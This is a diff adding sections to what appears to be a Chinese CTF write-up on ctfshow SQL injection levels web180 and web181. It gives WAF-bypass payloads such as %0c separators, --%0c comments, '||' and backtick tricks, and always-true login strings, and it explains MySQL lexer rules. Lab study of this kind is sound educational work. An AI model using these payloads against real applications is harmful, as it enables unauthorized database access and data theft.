@@ -3,7 +3,7 @@ title: "ctfshow-WEB入门（sql注入）"
 description: "ctfshow-WEB入门（sql注入）"
 image: "/assets/光下的西施.jpg"
 date: 2026-11-25
-updated: 2026-11-29
+updated: 2026-11-30
 categories:
   - 学习
 tags:
@@ -877,7 +877,7 @@ for c in enc:
 print(flag)
 ```
 
-#### 一个编码坑
+#### 一个编码的坑
 
 用 python 的 `urllib.parse.quote()` 给 payload 做 URL 编码时，默认会把 `+` 编码成 `%2B`。这样 `--+` 到了服务器就变成字面加号，注释失效，接口直接空响应。要写成 `quote(payload, safe="+")`，让 `+` 保持原样，PHP 才会把它解码成空格。手写 URL 或在浏览器输入框里打就没问题。
 
@@ -1540,3 +1540,311 @@ web178 的空白符族（`%09`、`%0a`、`%0b`）大部分被拦，**括号 `( )
 ```
 
 ![img](/assets/ctfshow-web-sqli/f18d5c8e-afde-45bd-a11d-75c571a9de18.png)
+
+### web180
+
+![image-20261130201423613](/assets/ctfshow-web-sqli/image-20261130201423613.png)
+
+注释符被封了。前面几题一直用 `%23`（`#`）收尾， `#` 在这里进了黑名单。
+
+#### 探测：`%23` 失效，`--%0c` 接管
+
+```
+1'%0cand%0c1=1%23      -> 空响应        ← # 被拦
+1'%0cand%0c1=1--%0c    -> admin 正常    ← -- 后面跟换页符，合法注释
+1'%0cand%0c1=2--%0c    -> 查询失败（假信号正常）
+'or'1'='1'%23          -> 空响应
+'or'1'='1'--%0c        -> 全表 22 行
+```
+
+`--%0c` 为什么能当注释：MySQL 要求 `--` 后面跟一个空白符才算注释，而换页符 `%0c` 正好在 MySQL 的空白符名单里（空格、Tab、换行、回车、换页）。
+
+#### `--` 后面跟什么要测一下才知道
+
+把各种控制字符都试一遍：
+
+| `--` 后的字符 | 结果 |
+|---|---|
+| `%09` `%0a` `%0b` `%0d` | 被 WAF 拦 |
+| `%0c` | 可用 |
+| `%0e` `%0f` `%10` `%11` `%12` | 可用 |
+
+```
+1'%0eand%0e1=1--%0e   -> 空响应    ← %0e 当分隔符不行
+1'%0cand%0c1=1--%0c   -> admin 正常 ← %0c 两用
+```
+
+- **`%0c` 是能够两用**：既能当 token 分隔符（`select%0c1,2`），又能当 `--` 后的注释终止符
+- **`%0e`~`%12` 只能当注释终止符**：MySQL 词法里真正的空白符只有空格、Tab、换行、回车、换页；`%0e` 以上只是“`--` 注释判定能接受的非字母数字字符”，分隔 token 不行
+
+##### Q1：什么叫 token 分隔符？
+
+MySQL 拿到 SQL 字符串后，第一步是**切成一个个词**（词法单元，token）：关键字、标识符、数字、逗号、字符串……切开之后才交给语法分析。
+
+```sql
+select 1     →  [select] [1]      两个 token：关键字 + 数字
+select1      →  [select1]         一个 token：标识符（列名）
+```
+
+中间那个空格没了，两个词就粘成一个。所以分隔符的作用是告诉词法分析器“这个词到这里结束”。
+
+MySQL 8.0：
+
+```
+select\x0c1   →  1                       0x0C 是空白，正常切开
+select\x0e1   →  ERROR 1064 near '1'     0x0E 不是空白，粘成一个标识符，语法崩
+```
+
+MySQL 认作空白的只有这 6 个字符：
+
+| 字符 | 十六进制 | URL 写法 |
+|---|---|---|
+| 空格 | 0x20 | `%20` 或 `+` |
+| Tab | 0x09 | `%09` |
+| 换行 | 0x0A | `%0a` |
+| 垂直制表 | 0x0B | `%0b` |
+| 换页 | 0x0C | `%0c` |
+| 回车 | 0x0D | `%0d` |
+
+##### Q2：“`--` 注释判定能接受的非字母数字字符”是什么意思？
+
+MySQL 手册对 `--` 注释的规定是：`--` 后面必须跟**至少一个空白符或控制字符**。注意是“或”——判据比空白宽得多：**任何控制字符**（0x00–0x1F 以及 0x7F）都算。
+
+```
+select 1--\x0c   →  1    
+select 1--\x0e   →  1    
+select 1--\x10   →  1    
+select 1--\x7f   →  1    （DEL 也算控制字符）
+```
+
+所以那句话的意思是：读到 `--` 时，只要下一个字节是控制字符（哪怕它不是空白），MySQL 就认为注释开始了。它只用来**判断注释从哪开始**，不负责“把两个词隔开”。
+
+| 字符 | 能当 token 分隔符吗 | 能终止 `--` 注释吗 |
+|---|---|---|
+| `0x0C` 换页 | 能 | 能 |
+| `0x0E` | 不能 | 能 |
+| `0x10` | 不能 | 能 |
+| `0x7F` DEL | 不能 | 能 |
+
+**`%0c` 同时满足两套规则，`%0e` 以上只满足注释那个宽松规则。**
+
+##### Q3：这对 payload 有什么实际影响？
+
+web180 里每个空格位置都要用 `%0c`，同一个字符要同时干两件事：
+
+```sql
+1'%0cunion%0cselect%0c1,2,password%0cfrom%0c...--%0c
+   ↑            ↑                    ↑          ↑
+  分隔          分隔                 分隔       终止注释
+```
+
+如果把某个位置换成 `%0e`：
+
+```sql
+1'%0eunion%0e...
+```
+
+第一个位置是“分隔 token”，`0x0E` 不合格 → 粘词 → 1064 → 空响应。
+
+#### 法1：万能密码
+
+```
+'or'1'='1'--%0c
+```
+
+![image-20261130201305284](/assets/ctfshow-web-sqli/image-20261130201305284.png)
+
+拼接后是
+
+```
+$sql = "select id,username,password from ctfshow_user where username !='flag' and id = ''or'1'='1'--%0c' limit 1;";
+```
+
+`$sql = "select id,username,password from ctfshow_user where username !='flag' and id = ''`因为`id=''`为空，与`$sql = "select id,username,password from ctfshow_user where username !='flag'`and连接所以这串代码`$sql = "select id,username,password from ctfshow_user where username !='flag' and id = ''`为假，or后面的`'1'='1'`为真，所以整个句子的逻辑为真，返回所有行。`--%0c`已经把后面的内容注释掉了，所以对前面代码的句子没有影响。
+
+#### 法2：union + `%0c`
+
+```sql
+1'%0cunion%0cselect%0c1,2,password%0cfrom%0cctfshow_user%0cwhere%0cusername='flag'--%0c
+```
+
+![image-20261130202125945](/assets/ctfshow-web-sqli/image-20261130202125945.png)
+
+#### 法3：like（零括号）
+
+```sql
+-1'%0cor%0cusername%0clike%0c'%25f%25'--%0c
+```
+
+![image-20261130202137846](/assets/ctfshow-web-sqli/image-20261130202137846.png)
+
+`%` 通配符仍要写 `%25`，收尾换 `--%0c`。
+
+### web181
+
+![image-20261130203450736](/assets/ctfshow-web-sqli/image-20261130203450736.png)
+
+先拿 web180 的套路探测：
+
+```
+1'%0cor%0c1=1--%0c
+```
+
+能看到所有行，flag 就在里面——说明 `%0c` 在这一题依然可用。
+
+![image-20261130203549374](/assets/ctfshow-web-sqli/image-20261130203549374.png)
+
+#### 页面贴的 waf 是假的
+
+页面写的过滤函数是：
+
+```php
+function waf($str){
+  return preg_match('/ |\*|\x09|\x0a|\x0b|\x0c|\x00|\x0d|\xa0|\x23|\#|file|into|select/i', $str);
+}
+```
+
+把 `\x0c` 写进了黑名单，但探测的时候发现`%0c` **能用**。
+
+#### 法1：借模板尾部的引号，注释不用写了
+
+```sql
+-1'%0cor%0cusername%0clike%0c'flag
+```
+
+拼出来是：
+
+```sql
+select ... where username != 'flag' and id = '-1'<FF>or<FF>username<FF>like<FF>'flag' limit 1;
+```
+
+![image-20261130204659682](/assets/ctfshow-web-sqli/image-20261130204659682.png)
+
+#### 法2：零空格零注释
+
+```sql
+-1'||username='flag
+```
+
+`||` 是逻辑或，两边紧贴引号，没有用空格也没有用注释符。
+
+![image-20261130204903507](/assets/ctfshow-web-sqli/image-20261130204903507.png)
+
+##### Q1：这条 payload 是怎么拼进去的？
+
+模板还是：
+
+```sql
+select id,username,password from ctfshow_user
+where username != 'flag' and id = '【输入】' limit 1;
+```
+
+输入 `-1'||username='flag` 后：
+
+```sql
+select id,username,password from ctfshow_user
+where username != 'flag' and id = '-1' || username = 'flag' limit 1;
+                                  └┬─┘    └──────┬──────┘ └──┬──┘
+                            我们的 -1'     我们的 ||username=   'flag 没闭合
+                                 ↑                              ↑
+                          模板开引号+我们的 '          模板自带的尾部 ' 帮忙闭合
+```
+
+##### Q2：逻辑是怎么算的？
+
+`||` 在 MySQL 默认模式（`sql_mode` 不含 `PIPES_AS_CONCAT`）里就是**逻辑或**，等价 `or`。比较符 `=` 优先级高于 `||`，`AND` 又高于 `OR`，所以整句解析成：
+
+```sql
+(username != 'flag' AND id = '-1')  OR  (username = 'flag')
+```
+
+所以只有 flag 那行返回，`limit 1` 正好保留它。
+
+```sql
+SELECT username FROM (SELECT 1 id,'admin' username UNION ALL SELECT 26,'flag') t
+WHERE username != 'flag' AND id = '-1' || username = 'flag';
+```
+
+```
++----------+
+| username |
++----------+
+| flag     |
++----------+
+```
+
+##### Q3：为什么不用 `or` 而用 `||`？
+
+- `or username` 中间**必须有空白**，而这题正常的空格被封；`||username` 紧贴也合法，正好躲过空格过滤
+- `||` 是运算符符号，**自带 token 边界**，一个字符同时解决“分隔”和“逻辑或”两件事
+
+##### Q4：`||` 有个前提——sql_mode
+
+只有默认模式下 `||` 才是“或”。如果 MySQL 开了 `PIPES_AS_CONCAT`，它会变成**字符串拼接**
+
+```sql
+SET SESSION sql_mode='PIPES_AS_CONCAT';
+SELECT '-1' || 'abc';        -- 结果 '-1abc'
+```
+
+同样那条 WHERE 在 `PIPES_AS_CONCAT` 下返回的是 **admin** 而不是 flag——整句被解析成了完全不同的比较链。所以这条 payload 能命中 flag，说明靶场用的是默认 sql_mode；真实环境若开了这个模式，就得改回 `or` 写法。
+
+#### 法3：反引号也行
+
+（把 `username` 钉回“列”的身份，见 web178 的 Q1）：
+
+```sql
+9999'or`username`='flag
+```
+
+![image-20261130210411941](/assets/ctfshow-web-sqli/image-20261130210411941.png)
+
+##### Q1：反引号版是怎么拼、怎么算的？
+
+拼进模板后：
+
+```sql
+select id,username,password from ctfshow_user
+where username != 'flag' and id = '9999'or`username`='flag' limit 1;
+                                  └──┬──┘└┬┘└────┬────┘└──┬──┘
+                                9999'+闭合 or 反引号列名 ='flag 未闭合
+```
+
+`9999` 只是个表里不存在的 id（和 `-1` 同作用）；用纯数字还有个附带好处：万一 WAF 封了减号，数字版不受影响。
+
+**为什么能贴着写**：`'9999'or` 里，前一个 `'` 结束字符串，`or` 是字母，边界天然分明；而 `or` 后面紧跟的是一个反引号（`username` 被反引号包住），反引号不属于标识符字符集，`or` 这个 token 到这里就结束了。两个“免空格”点都是靠“字符类型突变”实现的。
+
+逻辑和 `||` 版一样，`AND` 高于 `OR`：
+
+```sql
+(username != 'flag' AND id = '9999')  OR  (username = 'flag')
+```
+
+左半边恒假（id=9999 不存在），右半边对 flag 行为真 → 只返回 flag 行。
+
+**关键在反引号**。如果写成单引号 `9999'or'username'='flag'`，`'username'` 就是**字符串常量**而不是列了
+
+```sql
+-- 反引号版：username 是列，逐行代入该行的值 → 返回 flag 行
+WHERE username != 'flag' AND id = '9999'or`username`='flag'
+
+-- 单引号版：'username' 是常量，和任何行数据无关 → 0 行
+WHERE username != 'flag' AND id = '9999'or'username'='flag'
+```
+
+直接看两个表达式算出来什么：
+
+```sql
+SELECT 'username'='flag' AS 单引号, `username`='flag' AS 反引号
+FROM (SELECT 'flag' username) x;
+```
+
+```
++--------+--------+
+| 单引号 | 反引号 |
++--------+--------+
+|      0 |      1 |
++--------+--------+
+```
+
+`'username'='flag'` 是常量 "username" 和 "flag" 比 → 假；`` `username`='flag' `` 是该行列值 "flag" 和 "flag" 比 → 真。**想引用列又不想用空格，反引号是最短路径。**
